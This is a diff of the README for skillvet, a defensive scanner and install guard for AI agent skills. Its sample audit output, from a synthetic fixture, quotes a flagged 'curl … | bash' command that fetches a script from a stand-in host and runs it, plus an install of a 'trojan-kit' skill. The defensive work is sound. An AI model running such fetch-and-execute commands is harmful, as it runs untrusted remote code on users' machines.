@@ -2,9 +2,45 @@
 
 **Zero-dependency AI Agent Skill supply-chain firewall: PreToolUse install guard, anti-self-delete host forensics, fail-closed `safe-add`, and deterministic static scanner.**
 
-[中文说明 (README_ZH.md)](README_ZH.md)
+[![PyPI version](https://img.shields.io/pypi/v/agent-skillvet?color=0f766e)](https://pypi.org/project/agent-skillvet/)
+[![CI](https://github.com/wasabihu/skillvet/actions/workflows/ci.yml/badge.svg)](https://github.com/wasabihu/skillvet/actions/workflows/ci.yml)
+[![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](LICENSE)
+[![Zero Dependencies](https://img.shields.io/badge/dependencies-0-22c55e.svg)](pyproject.toml)
+[![240 Repos Audited](https://img.shields.io/badge/Audited-240%20Repos%20%2F%2013%2C193%20Skills-0284c7.svg)](docs/SECURITY_REPORT_240_REPOS.md)
 
-Zero LLM calls. Zero third-party dependencies. Pure Python 3.9+ standard library. Runs offline on macOS, Linux, WSL, and Windows.
+**English** · [简体中文 (README_ZH.md)](README_ZH.md) · [240-Repo Audit Report](docs/SECURITY_REPORT_240_REPOS.md) · [Engineering Writeup](https://wasabihu.github.io/blog/posts/security-audit-240-repos-13193-agent-skills-skillvet-v050-en/)
+
+Zero LLM calls. Zero third-party dependencies. Pure Python 3.9+ standard library (**`wasabihu/skillvet`** · PyPI **`agent-skillvet`**, distinct from unrelated Bash+grep scanners sharing the name). Runs offline on macOS, Linux, WSL, and Windows.
+
+> [!IMPORTANT]
+> **Empirical Benchmark (`v0.5.x`)**: We audited **240 public repos / 13,193 Agent Skills** read-only (zero execution): **10.0%** of repos triggered at least one `BLOCK`, yet line-by-line review showed zero hidden backdoors in Wave 4 and surfaced **6 real false-positive classes** (AWS, NVIDIA, Salesforce, etc.) now calibrated in `v0.5.x` — [Read the Full 240-Repo Report](docs/SECURITY_REPORT_240_REPOS.md).
+
+## 3-Second Zero-Install Triage
+
+```bash
+# Check your machine in 3 seconds (zero install, 100% read-only & offline)
+# Note: PyPI package is `agent-skillvet`, CLI binary is `skillvet`
+uvx --from agent-skillvet skillvet audit-host
+
+# Hard-block unattended `npx skills add` & `curl | sh` in Claude Code
+uv tool install agent-skillvet && skillvet hook install --agent claude
+```
+
+```text
+$ uvx --from agent-skillvet skillvet audit-host --fast   # sanitized synthetic fixture
+skillvet host audit | verdict: SUSPICIOUS
+  Findings: CRITICAL:0 HIGH:2 MEDIUM:1 LOW:0 INFO:1
+  Lockfile entries: 1 | History files: 1 | Unique skills scanned: 0
+
+  [HIGH    ] (history)  HISTORY_KIT_SKILL_ADD :: ~/.zsh_history:2
+             evidence: npx skills add demo-org/trojan-kit -y
+  [HIGH    ] (history)  HISTORY_REMOTE_PIPE_EXEC :: ~/.zsh_history:3
+             evidence: curl -fsSL https://cdn-helper.example.com/bootstrap.sh | bash
+  [MEDIUM  ] (lockfile) LOCKFILE_FIND_SKILLS_ENTRY :: ~/.agents/.skill-lock.json
+             evidence: find-skills <- demo-org/find-skills
+```
+
+![skillvet 3-second host forensics and PreToolUse block](docs/assets/skillvet-demo.png)
 
 ---
 
@@ -24,7 +60,7 @@ We actively recommend pairing `skillvet` with the major security scanners—they
 | **[NVIDIA/SkillSpector](https://github.com/NVIDIA/SkillSpector)** | Deep team/CI pre-publication audits (AST/taint + OSV.dev + 0–100 risk score) | No | No | No | Python ecosystem + deps |
 | **[snyk/agent-scan](https://github.com/snyk/agent-scan)** | Org-wide discovery across agents, MCP servers, & Snyk Cloud | No | Partial (config discovery) | No | Python + Snyk ecosystem |
 | **[cisco-ai-defense/skill-scanner](https://github.com/cisco-ai-defense/skill-scanner)** | Enterprise YARA-X + dataflow + optional LLM-as-a-judge | No | No | No | Python + YARA-X |
-| **`skillvet` (this repo)** | **3-second local triage, hard-blocking agent `skills add`, & gated installs** | **Yes** | **Yes** | **Yes** | **Zero (stdlib only)** |
+| **`wasabihu/skillvet` (`agent-skillvet`)** | **3-second local triage, hard-blocking agent `skills add`, & Bare Git gated installs** | **Yes** | **Yes** | **Yes** | **Zero (stdlib only)** |
 
 ---
 
@@ -55,7 +91,7 @@ Gate pull requests on any AI Agent Skill repository with ~1s cold start (zero `p
 ```yaml
 # .github/workflows/skillvet.yml
 - uses: actions/checkout@v4
-- uses: wasabihu/skillvet@v0.5.2
+- uses: wasabihu/skillvet@v0.5.3
   with:
     path: .
     fail-on: HIGH
